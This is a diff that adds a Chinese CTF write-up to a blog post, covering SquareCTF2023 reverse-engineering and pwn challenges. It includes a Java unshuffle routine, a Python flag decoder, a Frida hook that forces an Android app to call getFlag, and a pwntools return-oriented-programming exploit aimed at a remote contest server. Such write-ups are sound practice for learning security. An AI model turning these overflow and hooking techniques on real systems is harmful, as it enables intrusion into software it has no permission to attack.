@@ -78,7 +78,7 @@
     
     <!--- Seo Part-->
     
-    <link rel="canonical" href="https://j1ya-22.github.io/2026/12/19/squarectf2023部分wp/"/>
+    <link rel="canonical" href="https://j1ya-22.github.io/2026/11/19/squarectf2023部分wp/"/>
     <meta name="robots" content="index,follow">
     <meta name="googlebot" content="index,follow">
     <meta name="revisit-after" content="1 days">
@@ -88,14 +88,15 @@
         <meta name="description" content="Hexo Theme Redefine, Redefine Your Hexo Journey.">
 <meta property="og:type" content="article">
 <meta property="og:title" content="SquareCTF2023部分wp">
-<meta property="og:url" content="https://j1ya-22.github.io/2026/12/19/SquareCTF2023%E9%83%A8%E5%88%86wp/index.html">
+<meta property="og:url" content="https://j1ya-22.github.io/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/index.html">
 <meta property="og:site_name" content="j1ya">
 <meta property="og:description" content="Hexo Theme Redefine, Redefine Your Hexo Journey.">
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://j1ya-22.github.io/images/redefine-og.webp">
-<meta property="article:published_time" content="2026-12-19T14:16:04.000Z">
-<meta property="article:modified_time" content="2026-12-19T14:16:04.394Z">
+<meta property="article:published_time" content="2026-11-19T14:16:04.000Z">
+<meta property="article:modified_time" content="2026-12-19T14:23:03.062Z">
 <meta property="article:author" content="j1ya">
+<meta property="article:tag" content="frida">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:image" content="https://j1ya-22.github.io/images/redefine-og.webp">
     
@@ -534,27 +535,58 @@
 					<div class="article-meta-info">
     <span class="article-date article-meta-item">
         <i class="fa-regular fa-pen-fancy"></i>&nbsp;
-        <span class="desktop">2026-12-19 22:16:04</span>
-        <span class="mobile">2026-12-19 22:16:04</span>
+        <span class="desktop">2026-11-19 22:16:04</span>
+        <span class="mobile">2026-11-19 22:16:04</span>
         <span class="hover-info">创建</span>
     </span>
     
         <span class="article-date article-meta-item">
             <i class="fa-regular fa-wrench"></i>&nbsp;
-            <span class="desktop">2026-12-19 22:16:04</span>
-            <span class="mobile">2026-12-19 22:16:04</span>
+            <span class="desktop">2026-12-19 22:23:03</span>
+            <span class="mobile">2026-12-19 22:23:03</span>
             <span class="hover-info">更新</span>
         </span>
     
 
     
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/%E6%AF%94%E8%B5%9Bwp/">比赛wp</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+        <span class="article-tags article-meta-item">
+            <i class="fa-regular fa-tags"></i>&nbsp;
+            <ul>
+                
+                    <li>
+                        <a href="/tags/frida/">frida</a>&nbsp;
+                    </li>
+                
+            </ul>
+        </span>
     
 
     
     
+        <span class="article-wordcount article-meta-item">
+            <i class="fa-regular fa-typewriter"></i>&nbsp;<span>689 字</span>
+        </span>
+    
     
         <span class="article-min2read article-meta-item">
-            <i class="fa-regular fa-clock"></i>&nbsp;<span>1 分钟</span>
+            <i class="fa-regular fa-clock"></i>&nbsp;<span>3 分钟</span>
         </span>
     
     
@@ -573,7 +605,137 @@
 
 
 		<div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
-			
+			<h1 id="Reverse"><a href="#Reverse" class="headerlink" title="Reverse"></a>Reverse</h1><h2 id="Guess-the-password"><a href="#Guess-the-password" class="headerlink" title="Guess the password"></a>Guess the password</h2><p>shuffle函数通过伪随机数打乱</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1797686533120-aff97a44-dbeb-4da4-96ec-7e95c980b76f.png"
+                      class="" title="img"
+                >
+
+<p>用java还原</p>
+<div class="code-container" data-rel="Java"><figure class="iseeu highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> java.util.*;</span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">Main</span> &#123;</span><br><span class="line">    <span class="keyword">static</span> <span class="type">byte</span>[] hexToBytes(String hex) &#123;</span><br><span class="line">        <span class="type">byte</span>[] result = <span class="keyword">new</span> <span class="title class_">byte</span>[hex.length() / <span class="number">2</span>];</span><br><span class="line">        <span class="keyword">for</span> (<span class="type">int</span> <span class="variable">i</span> <span class="operator">=</span> <span class="number">0</span>; i &lt; result.length; i++) &#123;</span><br><span class="line">            result[i] = (<span class="type">byte</span>) Integer.parseInt(</span><br><span class="line">                hex.substring(i * <span class="number">2</span>, i * <span class="number">2</span> + <span class="number">2</span>), <span class="number">16</span></span><br><span class="line">            );</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> result;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">static</span> String <span class="title function_">bytesToHex</span><span class="params">(<span class="type">byte</span>[] data)</span> &#123;</span><br><span class="line">        <span class="type">StringBuilder</span> <span class="variable">result</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">StringBuilder</span>();</span><br><span class="line">        <span class="keyword">for</span> (<span class="type">byte</span> b : data) &#123;</span><br><span class="line">            result.append(String.format(<span class="string">&quot;%02x&quot;</span>, b &amp; <span class="number">0xff</span>));</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> result.toString();</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">static</span> <span class="type">byte</span>[] unshuffle(<span class="type">byte</span>[] data) &#123;</span><br><span class="line">        <span class="type">Random</span> <span class="variable">random</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Random</span>(<span class="number">1080</span> * <span class="number">2205</span>);</span><br><span class="line">        <span class="type">int</span>[] indexes = <span class="keyword">new</span> <span class="title class_">int</span>[data.length];</span><br><span class="line">        <span class="keyword">for</span> (<span class="type">int</span> <span class="variable">i</span> <span class="operator">=</span> <span class="number">0</span>; i &lt; data.length; i++) &#123;</span><br><span class="line">            indexes[i] = random.nextInt(data.length);</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">for</span> (<span class="type">int</span> <span class="variable">i</span> <span class="operator">=</span> data.length - <span class="number">1</span>; i &gt;= <span class="number">0</span>; i--) &#123;</span><br><span class="line">            <span class="type">int</span> <span class="variable">j</span> <span class="operator">=</span> indexes[i];</span><br><span class="line">            <span class="type">byte</span> <span class="variable">temp</span> <span class="operator">=</span> data[i];</span><br><span class="line">            data[i] = data[j];</span><br><span class="line">            data[j] = temp;</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> data;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> &#123;</span><br><span class="line">        <span class="type">String</span> <span class="variable">shuffled</span> <span class="operator">=</span><span class="string">&quot;5dfd1ac9741873dbb889fc5f6362af39c7e8085ea3d952974f37ca66e6f6c597&quot;</span>;</span><br><span class="line">        <span class="type">byte</span>[] data = hexToBytes(shuffled);</span><br><span class="line">        System.out.println(bytesToHex(unshuffle(data)));</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
+
+<p>还原哈希值后去<a class="link"   target="_blank" rel="noopener" href="https://md5decrypt.net/en/Sha256/%E6%9F%A5%E6%89%BE%E5%AF%86%E7%A0%81%E5%BE%97%E5%88%B0SQSQSQ" >https://md5decrypt.net/en/Sha256/查找密码得到SQSQSQ<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
+<p>输入密码得到flag</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1797686782459-44e8ae77-8a82-4ce7-acce-7331c37f479d.png"
+                      class="" title="img"
+                >
+
+<h2 id="there-is-a-bug"><a href="#there-is-a-bug" class="headerlink" title="there is a bug"></a>there is a bug</h2><p>代码提示需要调用getFlag方法</p>
+<p>SharedPreferences对象并没有实际内容</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700291765254-b5867834-03c3-4eb2-bd8d-28295f17e3bb.png"
+                      class="" title="img"
+                >
+
+<p>getFlag方法最终会调用so层</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1797662606792-891c4001-d5ed-4b47-b72f-cd0f02353ffb.png"
+                      class="" title="img"
+                >
+
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700291775114-7c2fd524-a233-4461-bda6-df8a4701d27a.png"
+                      class="" title="img"
+                >
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">enc=[<span class="number">0xA6</span>,<span class="number">0x70</span>,<span class="number">0x82</span>,<span class="number">0xB</span>,<span class="number">0xAC</span>,<span class="number">0xF2</span>,<span class="number">0x43</span>,<span class="number">0xC7</span>,<span class="number">0xAF</span>,<span class="number">0x72</span>,<span class="number">0x4B</span>,<span class="number">0x20</span>,<span class="number">0xF5</span>,<span class="number">0x6F</span>,<span class="number">0x74</span>,<span class="number">0x48</span>,<span class="number">0xF0</span>,<span class="number">0x8E</span>,<span class="number">0x45</span>,<span class="number">0xFB</span>,<span class="number">0xB6</span>,<span class="number">0xA3</span>,<span class="number">0x15</span>,<span class="number">0x78</span>,<span class="number">0xD6</span>,<span class="number">0x23</span>,<span class="number">0x4</span>,<span class="number">0x1A</span>,<span class="number">0x70</span>,<span class="number">0x8D</span>,<span class="number">0x8D</span>,<span class="number">0x0</span>]</span><br><span class="line">s=<span class="string">&#x27;android/&#x27;</span></span><br><span class="line">n=<span class="number">87</span></span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0x1f</span>):</span><br><span class="line">    tmp=enc[i]</span><br><span class="line">    v8=n^<span class="built_in">ord</span>(s[n%<span class="number">8</span>])</span><br><span class="line">    enc[i]=tmp-v8*v8</span><br><span class="line">    n=tmp</span><br><span class="line">    <span class="built_in">print</span>(<span class="built_in">chr</span>(enc[i]&amp;<span class="number">0xff</span>),end=<span class="string">&#x27;&#x27;</span>)</span><br><span class="line"><span class="comment">#flag&#123;i_forgot_to_make_the_call&#125;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>或者可以写frida主动调用，替换click方法为getFlag方法</p>
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="title class_">Java</span>.<span class="title function_">perform</span>(<span class="function">() =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">const</span> A = <span class="title class_">Java</span>.<span class="title function_">use</span>(<span class="string">&quot;com.example.authenticator.MainActivity&quot;</span>);</span><br><span class="line"></span><br><span class="line">    A.<span class="property">click</span>.<span class="property">implementation</span> = <span class="keyword">function</span> (<span class="params">view</span>) &#123;</span><br><span class="line">        <span class="keyword">const</span> b = <span class="variable language_">this</span>.<span class="property">binding</span>.<span class="property">value</span>;</span><br><span class="line">        <span class="keyword">const</span> sp = <span class="variable language_">this</span>.<span class="title function_">getSharedPreferences</span>(<span class="string">&quot;file.txt&quot;</span>, <span class="number">0</span>);</span><br><span class="line">        <span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="variable language_">this</span>.<span class="title function_">getFlag</span>(</span><br><span class="line">            b.<span class="property">sampleText</span>.<span class="property">value</span>,</span><br><span class="line">            b.<span class="property">editTextTextPassword</span>.<span class="property">value</span>,</span><br><span class="line">            <span class="variable language_">this</span>,</span><br><span class="line">            sp</span><br><span class="line">        ));</span><br><span class="line">    &#125;;</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure></div>
+
+<h1 id="kidz-corner"><a href="#kidz-corner" class="headerlink" title="kidz-corner"></a>kidz-corner</h1><h2 id="sandbox"><a href="#sandbox" class="headerlink" title="sandbox"></a>sandbox</h2><p>一次只让输一个单词，那就绕过空格</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700289455597-6a2bfc98-12e1-4052-86f9-25da1b26fec4.png"
+                      class="" title="img"
+                >
+
+<h2 id="roplon-1"><a href="#roplon-1" class="headerlink" title="roplon-1"></a>roplon-1</h2><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288626333-c3e01a40-69c5-448d-b874-6f5e2d0b80f2.png"
+                      class="" title="img"
+                >
+
+<p>buf在bss段</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700289255869-e165ed52-6e4b-4465-9337-9fce4e8bf15d.png"
+                      class="" title="img"
+                >
+
+<p>有cat_flag函数，把命令（字符串写到buf），ls和shasum_flag同理</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288657333-432515ec-653c-419a-ab3b-3dae430a8498.png"
+                      class="" title="img"
+                >
+
+<p>有system函数</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288746079-98d4e844-c2cb-4f91-aeb7-a2bdebc1e4e1.png"
+                      class="" title="img"
+                >
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">from</span> struct <span class="keyword">import</span> pack</span><br><span class="line"><span class="comment">#from LibcSearcher import *</span></span><br><span class="line">context(arch=<span class="string">&quot;amd64&quot;</span>,os=<span class="string">&quot;linux&quot;</span>,log_level=<span class="string">&quot;debug&quot;</span>)</span><br><span class="line">p=remote(<span class="string">&#x27;184.72.87.9&#x27;</span>,<span class="number">8007</span>)</span><br><span class="line"><span class="comment">#p=process(&#x27;./roplon&#x27;)</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">s</span>(<span class="params">a</span>) : p.send(a)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">sa</span>(<span class="params">a, b</span>) : p.sendafter(a, b)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">sl</span>(<span class="params">a</span>) : p.sendline(a)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">sla</span>(<span class="params">a, b</span>) : p.sendlineafter(a, b)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">r</span>() : <span class="keyword">return</span> p.recv()</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">pr</span>() : <span class="built_in">print</span>(p.recv())</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">rl</span>(<span class="params">a</span>) : <span class="keyword">return</span> p.recvuntil(a)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">inter</span>() : p.interactive()</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">get_addr</span>():</span><br><span class="line">	<span class="keyword">return</span> u64(p.recvuntil(<span class="string">b&#x27;\x7f&#x27;</span>)[-<span class="number">6</span>:].ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line"></span><br><span class="line">cat_flag=<span class="number">0x4011c0</span></span><br><span class="line">do_thing=<span class="number">0x40122c</span></span><br><span class="line">ret=<span class="number">0x40101a</span></span><br><span class="line">payload1=<span class="string">b&#x27;a&#x27;</span>*(<span class="number">16</span>+<span class="number">8</span>)+p64(cat_flag)+p64(do_thing)+p64(ret)</span><br><span class="line">sla(<span class="string">&quot;what thing would you like to do?\n1: ls -lh flag.txt\n2: shasum flag.txt&quot;</span>,payload1)</span><br><span class="line">inter()</span><br></pre></td></tr></table></figure></div>
+
+<p>通过调试看返回main再执行system会遇到什么问题</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288226769-99f0b614-8d50-4b9a-9641-77061e4d80c1.png"
+                      class="" title="img"
+                >
+
+<p>调用system前，发现此时的command参数已经被修改了</p>
+<p>因为system的参数必然从rdi中获取，此时rdi存储的是buf的地址</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288362993-a3a1e08b-bcc5-42db-9f71-490c10d3acd0.png"
+                      class="" title="img"
+                >
+
+<p>往上找到刚给buf赋值的时候</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700287988912-45558c2f-2f89-4d1b-818e-9e5503034760.png"
+                      class="" title="img"
+                >
+
+<p>再次调用main的时候已经rdi被修改了</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288175782-1baec6cc-34f3-47a3-8bb4-50aa9458757c.png"
+                      class="" title="img"
+                >
+
+<p>去看汇编可以印证，把rax传给rdi，而rdi再重新调用main的时候大概率会被破坏，所以这里并不能返回main再去执行system</p>
+<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/2026/11/19/SquareCTF2023%E9%83%A8%E5%88%86wp/1700288289353-2dbb4748-723c-453e-98de-f141a9d23284.png"
+                      class="" title="img"
+                >
+
 		</div>
 
 		
@@ -583,15 +745,15 @@
         <li><strong>标题:</strong> SquareCTF2023部分wp</li>
         <li><strong>作者:</strong> j1ya</li>
         <li><strong>创建于
-                :</strong> 2026-12-19 22:16:04</li>
+                :</strong> 2026-11-19 22:16:04</li>
         
             <li>
                 <strong>更新于
-                    :</strong> 2026-12-19 22:16:04
+                    :</strong> 2026-12-19 22:23:03
             </li>
         
         <li>
-            <strong>链接:</strong> https://j1ya-22.github.io/2026/12/19/SquareCTF2023部分wp/
+            <strong>链接:</strong> https://j1ya-22.github.io/2026/11/19/SquareCTF2023部分wp/
         </li>
         <li>
             <strong>
@@ -609,6 +771,14 @@
 		</div>
 		
 
+		
+		<ul class="post-tags-box text-lg mt-1.5 flex-wrap justify-center flex md:hidden">
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/frida/">#frida</a>&nbsp;
+			</li>
+			
+		</ul>
 		
 
 		
@@ -704,7 +874,7 @@
 	<div class="post-toc">
 		<div class="toc-title">目录</div>
 		<div class="page-title">SquareCTF2023部分wp</div>
-		
+		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#Reverse"><span class="nav-text">Reverse</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#Guess-the-password"><span class="nav-text">Guess the password</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#there-is-a-bug"><span class="nav-text">there is a bug</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#kidz-corner"><span class="nav-text">kidz-corner</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#sandbox"><span class="nav-text">sandbox</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#roplon-1"><span class="nav-text">roplon-1</span></a></li></ol></li></ol>
 
 	</div>
 </div>
@@ -736,7 +906,7 @@
                     </span>
                     
                         <span>
-                            共 166k 字
+                            共 166.7k 字
                         </span>
                     
                 </p>
